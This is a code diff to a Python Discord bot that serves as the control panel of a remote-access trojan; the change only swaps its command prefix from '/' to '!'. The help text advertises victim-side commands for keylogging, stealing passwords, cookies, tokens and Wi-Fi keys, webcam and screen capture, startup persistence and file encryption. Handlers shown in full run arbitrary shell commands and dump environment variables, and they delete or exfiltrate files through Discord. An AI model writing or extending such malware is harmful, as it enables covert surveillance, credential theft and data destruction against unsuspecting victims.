@@ -223,37 +223,37 @@ async def on_message(message):
 
     # ---- Windows-only commands: forward to the Windows agent via the relay ----
     win_only_cmds = (
-        "/screenshot", "/type", "/passwords", "/message", "/cookies", "/wallpaper",
-        "/tts", "/run", "/press", "/website", "/clipboard", "/webcam", "/powershell",
-        "/screenstream", "/keylogdump", "/keylogclear", "/tokensraw", "/filerun",
-        "/filehide", "/fileunhide", "/wifissids", "/wifipass", "/startup", "/shutdown",
-        "/restart", "/combine", "/encrypt", "/decrypt",
+        "!screenshot", "!type", "!passwords", "!message", "!cookies", "!wallpaper",
+        "!tts", "!run", "!press", "!website", "!clipboard", "!webcam", "!powershell",
+        "!screenstream", "!keylogdump", "!keylogclear", "!tokensraw", "!filerun",
+        "!filehide", "!fileunhide", "!wifissids", "!wifipass", "!startup", "!shutdown",
+        "!restart", "!combine", "!encrypt", "!decrypt",
     )
     all_cmds = win_only_cmds + (
-        "/cmd", "/systeminfo", "/environment", "/geolocation", "/listtasks",
-        "/killtask", "/currentdir", "/cd", "/listdir", "/listdirraw", "/download",
-        "/upload", "/delete", "/discord", "/help", "/exit",
+        "!cmd", "!systeminfo", "!environment", "!geolocation", "!listtasks",
+        "!killtask", "!currentdir", "!cd", "!listdir", "!listdirraw", "!download",
+        "!upload", "!delete", "!discord", "!help", "!exit",
     )
 
     # /help is always answered by the bot itself (works with or without an agent)
-    if lower == "/help":
+    if lower == "!help":
         help_message = (
-            "\n/help - This menu\n"
+            "\n!help - This menu\n"
             "\n-- host commands (work on Render without any agent) --\n"
-            "/systeminfo /environment /geolocation /listtasks /killtask [name] /cmd [cmd]\n"
-            "/currentdir /cd [dir] /listdir /listdirraw /download [path] /upload /delete [path] /discord\n"
+            "!systeminfo !environment !geolocation !listtasks !killtask [name] !cmd [cmd]\n"
+            "!currentdir !cd [dir] !listdir !listdirraw !download [path] !upload !delete [path] !discord\n"
             "\n-- Windows payload commands (forwarded to the Windows agent when connected) --\n"
-            "/screenshot /webcam /type [text] /message [title] [msg] /tts [text] /press [keys]\n"
-            "/wallpaper /clipboard /website [url] /run [path] /filerun [path] /powershell [script]\n"
-            "/screenstream [secs] /keylogdump /keylogclear /cookies /passwords /tokensraw\n"
-            "/filehide [path] /fileunhide [path] /wifissids /wifipass /startup /shutdown /restart\n"
-            "/combine [cmds] /encrypt [path] /decrypt [path] /exit\n"
-            "\nUse /status to see whether a Windows agent is connected.\n"
+            "!screenshot !webcam !type [text] !message [title] [msg] !tts [text] !press [keys]\n"
+            "!wallpaper !clipboard !website [url] !run [path] !filerun [path] !powershell [script]\n"
+            "!screenstream [secs] !keylogdump !keylogclear !cookies !passwords !tokensraw\n"
+            "!filehide [path] !fileunhide [path] !wifissids !wifipass !startup !shutdown !restart\n"
+            "!combine [cmds] !encrypt [path] !decrypt [path] !exit\n"
+            "\nUse !status to see whether a Windows agent is connected.\n"
         )
         await send_embed(message.channel.id, "Help Menu", f"```{help_message}```")
         return
 
-    if lower == "/status":
+    if lower == "!status":
         st = "connected" if AGENT_CONNECTED["value"] else "not connected"
         await send_embed(message.channel.id, "Status",
                           f"```Bot: {client.user}\nSession: {channel_name}\nWindows agent: {st}```")
@@ -269,7 +269,7 @@ async def on_message(message):
         return
 
     # ---- host commands (no agent connected) ----
-    if lower == "/systeminfo":
+    if lower == "!systeminfo":
         try:
             mem = psutil.virtual_memory()
             disk = psutil.disk_usage("/")
@@ -285,7 +285,7 @@ async def on_message(message):
             await send_embed(message.channel.id, "Error", f"```{str(e)}```")
         return
 
-    if lower == "/environment":
+    if lower == "!environment":
         try:
             out = "\n".join(f"{k}={v}" for k, v in os.environ.items())
             await _nr_send_text(message.channel, "Environment Variables", out, "env.txt")
@@ -293,7 +293,7 @@ async def on_message(message):
             await send_embed(message.channel.id, "Error", f"```{str(e)}```")
         return
 
-    if lower == "/listtasks":
+    if lower == "!listtasks":
         try:
             out = ""
             for p in psutil.process_iter(["pid", "name", "username"]):
@@ -306,7 +306,7 @@ async def on_message(message):
             await send_embed(message.channel.id, "Error", f"```{str(e)}```")
         return
 
-    if lower.startswith("/killtask "):
+    if lower.startswith("!killtask "):
         try:
             name = content[10:].strip()
             killed = 0
@@ -319,7 +319,7 @@ async def on_message(message):
             await send_embed(message.channel.id, "Error", f"```{str(e)}```")
         return
 
-    if lower.startswith("/cmd "):
+    if lower.startswith("!cmd "):
         try:
             out = _run_shell(content[5:])
             await _nr_send_text(message.channel, f"cmd: {content[5:]}", out, "cmd_output.txt")
@@ -327,11 +327,11 @@ async def on_message(message):
             await send_embed(message.channel.id, "Error", f"```{str(e)}```")
         return
 
-    if lower == "/currentdir":
+    if lower == "!currentdir":
         await send_embed(message.channel.id, "Current Directory", f"```{current_dir}```")
         return
 
-    if lower.startswith("/cd"):
+    if lower.startswith("!cd"):
         try:
             directory = content[4:].strip()
             if directory.lower() in PREDEFINED_DIRS:
@@ -349,7 +349,7 @@ async def on_message(message):
             await send_embed(message.channel.id, "Error", f"```{str(e)}```")
         return
 
-    if lower == "/listdir":
+    if lower == "!listdir":
         try:
             files = os.listdir(current_dir)
             if files:
@@ -364,7 +364,7 @@ async def on_message(message):
             await send_embed(message.channel.id, "Error", f"```{str(e)}```")
         return
 
-    if lower == "/listdirraw":
+    if lower == "!listdirraw":
         try:
             out = "\n".join(os.listdir(current_dir))
             await _nr_send_text(message.channel, f"Contents of {current_dir}", out, "listdir.txt")
@@ -372,7 +372,7 @@ async def on_message(message):
             await send_embed(message.channel.id, "Error", f"```{str(e)}```")
         return
 
-    if lower.startswith("/delete"):
+    if lower.startswith("!delete"):
         try:
             path = os.path.join(current_dir, content[8:].strip())
             if os.path.exists(path):
@@ -386,7 +386,7 @@ async def on_message(message):
             await send_embed(message.channel.id, "Error", f"```{str(e)}```")
         return
 
-    if lower == "/upload":
+    if lower == "!upload":
         try:
             if message.attachments:
                 for attachment in message.attachments:
@@ -402,7 +402,7 @@ async def on_message(message):
             await send_embed(message.channel.id, "Error", f"```{str(e)}```")
         return
 
-    if lower.startswith("/download"):
+    if lower.startswith("!download"):
         try:
             file_path = os.path.join(current_dir, content[10:].strip())
             if os.path.exists(file_path):
@@ -417,14 +417,14 @@ async def on_message(message):
             await send_embed(message.channel.id, "Error", f"```{str(e)}```")
         return
 
-    if lower == "/discord":
+    if lower == "!discord":
         try:
             await send_dc_embed(message.channel.id)
         except Exception as e:
             await send_embed(message.channel.id, "Error", f"```{str(e)}```")
         return
 
-    if lower == "/exit":
+    if lower == "!exit":
         try:
             await channel_.delete()
             await client.close()
@@ -432,7 +432,7 @@ async def on_message(message):
             await send_embed(message.channel.id, "Error", f"```{str(e)}```")
         return
 
-    if lower.startswith("/geolocation"):
+    if lower.startswith("!geolocation"):
         try:
             ip = get_public_ip()
             out = ""
